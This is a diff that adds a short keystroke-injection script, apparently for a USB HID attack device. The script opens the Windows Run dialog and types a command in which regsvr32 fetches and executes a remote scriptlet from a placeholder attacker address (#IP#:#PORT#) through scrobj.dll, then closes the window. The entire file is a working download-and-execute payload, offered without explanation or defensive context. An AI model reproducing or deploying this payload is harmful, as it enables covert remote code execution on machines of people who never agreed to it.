@@ -1,0 +1,7 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c regsvr32 /s /n /u /i:http://#IP#:#PORT#/a.sct scrobj.dll
+ENTER
+ALT f4
